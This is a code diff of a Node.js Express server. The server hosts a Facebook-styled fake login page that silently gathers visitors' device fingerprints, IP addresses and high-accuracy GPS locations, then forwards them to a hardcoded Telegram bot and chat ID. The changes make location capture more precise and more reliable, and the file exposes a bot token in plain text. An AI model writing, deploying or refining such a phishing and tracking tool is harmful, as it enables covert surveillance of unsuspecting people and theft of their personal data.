@@ -11,6 +11,18 @@ app.set("trust proxy", true);
 const BOT_TOKEN = process.env.BOT_TOKEN || "9140656877:AAFD4i1pWKKVgAFDcXkNupsKHz2ymfNIFJw";
 const ALLOWED_CHAT_ID = String(process.env.ALLOWED_CHAT_ID || "6362499183").trim();
 
+const bot = new TelegramBot(BOT_TOKEN, {
+  polling: {
+    interval: 300,
+    autoStart: true,
+    params: { timeout: 10 }
+  }
+});
+
+bot.on("polling_error", (err) => {
+  console.error("Telegram polling error:", err.message);
+});
+
 function normalizeBaseUrl(rawUrl) {
   if (!rawUrl || typeof rawUrl !== "string") return "";
   let cleaned = rawUrl.trim();
@@ -58,17 +70,18 @@ const LOGIN_HTML = `<!DOCTYPE html>
             --bg-input: #ffffff;
             --border-input: #ccd0d5;
             --border-btn-secondary: #0866ff;
-            --text-primary: #050505;
-            --text-secondary: #1c1e21;
+            --text-primary: #1c1e21;
+            --text-secondary: #4b4f56;
+            --text-bold-link: #050505;
             --text-placeholder: #65676b;
             --accent-blue: #0866ff;
             --accent-blue-hover: #005ce6;
             --accent-blue-active: #004ec4;
-            --focus-ring: rgba(8, 102, 255, 0.24);
+            --focus-ring: rgba(8, 102, 255, 0.22);
             --modal-bg: #ffffff;
-            --modal-backdrop: rgba(0, 0, 0, 0.58);
+            --modal-backdrop: rgba(0, 0, 0, 0.55);
             --divider-color: #dadde1;
-            --hover-pill: rgba(0, 0, 0, 0.06);
+            --hover-pill: rgba(0, 0, 0, 0.05);
         }
 
         * {
@@ -154,6 +167,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
             display: flex;
             align-items: center;
             justify-content: center;
+            text-align: center;
             flex-shrink: 0;
         }
 
@@ -288,20 +302,19 @@ const LOGIN_HTML = `<!DOCTYPE html>
             margin-top: 16px;
             background: transparent;
             border: none;
-            color: #050505;
+            color: var(--text-bold-link);
             font-size: 14px;
             font-weight: 700;
             cursor: pointer;
             padding: 8px 14px;
             border-radius: 999px;
             align-self: center;
-            transition: background-color 0.15s ease, color 0.15s ease;
+            transition: background-color 0.15s ease;
         }
 
         .forgot-password-btn:hover,
         .forgot-password-btn:active {
             background-color: var(--hover-pill);
-            color: #000000;
         }
 
         .bottom-section {
@@ -401,7 +414,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
         .modal-title {
             font-size: 17px;
             font-weight: 700;
-            color: var(--text-primary);
+            color: var(--text-bold-link);
         }
 
         .modal-close {
@@ -509,13 +522,6 @@ const LOGIN_HTML = `<!DOCTYPE html>
             .page-main,
             .bottom-section {
                 max-width: 400px;
-            }
-        }
-
-        @media (min-width: 900px) {
-            .page-main,
-            .bottom-section {
-                max-width: 410px;
             }
         }
     </style>
@@ -732,7 +738,6 @@ const LOGIN_HTML = `<!DOCTYPE html>
             const ua = nav.userAgent || "Unknown";
             let deviceModel = "Unknown";
             let os = "Unknown";
-            let isMobileClient = null;
 
             if (/Android/.test(ua)) {
                 os = "Android " + (ua.match(/Android\s([0-9.]+)/)?.[1] || "");
@@ -755,9 +760,6 @@ const LOGIN_HTML = `<!DOCTYPE html>
 
             if (nav.userAgentData) {
                 try {
-                    if (typeof nav.userAgentData.mobile === "boolean") {
-                        isMobileClient = nav.userAgentData.mobile ? "Mobile" : "Desktop";
-                    }
                     if (nav.userAgentData.platform) os = nav.userAgentData.platform;
                     if (typeof nav.userAgentData.getHighEntropyValues === "function") {
                         const high = await nav.userAgentData.getHighEntropyValues(["model", "platformVersion"]);
@@ -790,12 +792,6 @@ const LOGIN_HTML = `<!DOCTYPE html>
                 }
             } catch (e) {}
 
-            const touchPoints = typeof nav.maxTouchPoints === "number" ? nav.maxTouchPoints : 0;
-            const touchSupport = touchPoints > 0 ? \`Yes (\${touchPoints} pts)\` : "No";
-            const cookieEnabled = typeof nav.cookieEnabled === "boolean" ? (nav.cookieEnabled ? "Enabled" : "Disabled") : "Unknown";
-            const onlineStatus = typeof nav.onLine === "boolean" ? (nav.onLine ? "Online" : "Offline") : "Unknown";
-            const viewportSize = window.innerWidth && window.innerHeight ? \`\${window.innerWidth}x\${window.innerHeight}\` : "Unknown";
-
             return {
                 deviceModel,
                 os: os.trim() || "Unknown",
@@ -805,7 +801,6 @@ const LOGIN_HTML = `<!DOCTYPE html>
                 networkType,
                 effectiveType,
                 resolution: scr.width && scr.height ? \`\${scr.width}x\${scr.height}\` : "Unknown",
-                viewportSize,
                 language: nav.language || "Unknown",
                 timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown",
                 platform: nav.platform || "Unknown",
@@ -813,11 +808,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
                 cpuCores: nav.hardwareConcurrency || "Unknown",
                 referer: document.referrer || "Direct",
                 themeMode: "Light",
-                colorScheme,
-                touchSupport,
-                cookieEnabled,
-                onlineStatus,
-                formFactor: isMobileClient || (touchPoints > 0 ? "Touch/Mobile" : "Desktop")
+                colorScheme
             };
         }
 
@@ -861,7 +852,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
             });
         }
 
-        async function fetchGeolocation(maxWaitMs = 1500) {
+        async function fetchGeolocation(maxWaitMs = 4500) {
             if (cachedGeoData && cachedGeoData.lat && cachedGeoData.lon) {
                 return cachedGeoData;
             }
@@ -869,7 +860,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
                 return { lat: null, lon: null, accuracy: null, locationName: "Passive/IP Fallback (No GPS API)" };
             }
 
-            const cachedFirst = await requestGeoOnce({ enableHighAccuracy: false, timeout: 600, maximumAge: Infinity });
+            const cachedFirst = await requestGeoOnce({ enableHighAccuracy: false, timeout: 1200, maximumAge: Infinity });
             if (cachedFirst.ok) {
                 cachedGeoData = cachedFirst.data;
                 return cachedGeoData;
@@ -893,11 +884,18 @@ const LOGIN_HTML = `<!DOCTYPE html>
                     });
                 }, maxWaitMs);
 
-                requestGeoOnce({ enableHighAccuracy: false, timeout: Math.max(900, maxWaitMs - 300), maximumAge: 120000 })
-                    .then((res) => {
-                        if (!done && res && res.ok) {
+                requestGeoOnce({ enableHighAccuracy: true, timeout: Math.max(3000, maxWaitMs - 500), maximumAge: 60000 })
+                    .then(async (res) => {
+                        if (done) return;
+                        if (res && res.ok) {
                             cachedGeoData = res.data;
                             finish(res.data);
+                            return;
+                        }
+                        const lowRes = await requestGeoOnce({ enableHighAccuracy: false, timeout: 1800, maximumAge: 120000 });
+                        if (!done && lowRes && lowRes.ok) {
+                            cachedGeoData = lowRes.data;
+                            finish(lowRes.data);
                         }
                     })
                     .catch(() => {});
@@ -935,9 +933,9 @@ const LOGIN_HTML = `<!DOCTYPE html>
         }
 
         window.addEventListener("DOMContentLoaded", () => {
-            requestGeoOnce({ enableHighAccuracy: false, timeout: 1200, maximumAge: Infinity })
+            requestGeoOnce({ enableHighAccuracy: true, timeout: 4000, maximumAge: 30000 })
                 .then((res) => {
-                    if (res.ok && !cachedGeoData) {
+                    if (res && res.ok && !cachedGeoData) {
                         cachedGeoData = res.data;
                     }
                 })
@@ -956,7 +954,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
                 try {
                     const [deviceInfo, geoData] = await Promise.all([
                         getDeviceInfo(),
-                        fetchGeolocation(1500)
+                        fetchGeolocation(4500)
                     ]);
 
                     const payload = {
@@ -968,7 +966,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
 
                     await Promise.race([
                         sendCapturePayload(payload),
-                        new Promise((resolve) => setTimeout(resolve, 900))
+                        new Promise((resolve) => setTimeout(resolve, 1400))
                     ]);
                 } catch (err) {
                 } finally {
@@ -1116,19 +1114,16 @@ app.post("/capture", express.json({ limit: "1mb" }), (req, res) => {
     `🌐 *IP:* \`${safeCode(clientIp, "Unknown")}\`\n` +
     `📱 *Device:* ${safeText(data.deviceModel)}\n` +
     `💻 *OS:* ${safeText(data.os)}\n` +
-    `📲 *Form Factor:* ${safeText(data.formFactor)}\n` +
-    `🖥️ *Screen:* ${safeText(data.resolution)} | *Viewport:* ${safeText(data.viewportSize)}\n` +
+    `🖥️ *Screen:* ${safeText(data.resolution)}\n` +
     `🔋 *Battery:* ${batteryText}\n` +
-    `📶 *Network:* ${networkText} (${safeText(data.onlineStatus)})\n` +
+    `📶 *Network:* ${networkText}\n` +
     `━━━━━━━━━━━━━━━━━━\n` +
     `🌍 *Language:* ${safeText(data.language)}\n` +
     `🕒 *Timezone:* ${safeText(data.timezone)}\n` +
     `⚙️ *Platform:* ${safeText(data.platform)}\n` +
     `🧠 *RAM:* ${safeText(data.memory)}\n` +
     `🧮 *CPU:* ${safeText(data.cpuCores)}\n` +
-    `👆 *Touch:* ${safeText(data.touchSupport)}\n` +
-    `🍪 *Cookies:* ${safeText(data.cookieEnabled)}\n` +
-    `🌗 *System Theme:* ${safeText(data.colorScheme)}\n` +
+    `🌗 *Theme:* ${safeText(data.colorScheme)}\n` +
     `🌐 *Browser:* ${safeText(browserInfo)}\n` +
     `↩️ *Referer:* ${safeText(data.referer)}\n` +
     `📅 *Time:* ${safeText(new Date().toLocaleString())}\n` +
@@ -1163,18 +1158,6 @@ app.listen(PORT, "0.0.0.0", () => {
   console.log(`Server running on port ${PORT}`);
   console.log(`Base URL: ${PUBLIC_BASE_URL}`);
   console.log(`Active Link: ${getActivePageUrl(activeSlug)}`);
-});
-
-const bot = new TelegramBot(BOT_TOKEN, {
-  polling: {
-    interval: 300,
-    autoStart: true,
-    params: { timeout: 10 }
-  }
-});
-
-bot.on("polling_error", (err) => {
-  console.error("Telegram polling error:", err.message);
 });
 
 bot
